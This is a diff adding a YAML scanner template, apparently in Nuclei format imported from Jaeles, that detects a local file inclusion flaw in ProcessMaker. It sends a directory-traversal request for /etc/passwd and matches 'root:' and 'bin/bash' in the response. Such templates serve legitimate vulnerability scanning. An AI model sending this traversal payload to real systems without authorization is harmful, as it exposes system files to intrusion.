@@ -1,0 +1,27 @@
+id: jaeles-process-maker-lfi
+name: ProcessMaker LFI
+severity: high
+tags:
+- common
+- lfi
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /../../../../../../../../../../../../..//etc/passwd
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - bin/bash
+  - type: word
+    words:
+    - 'root:'
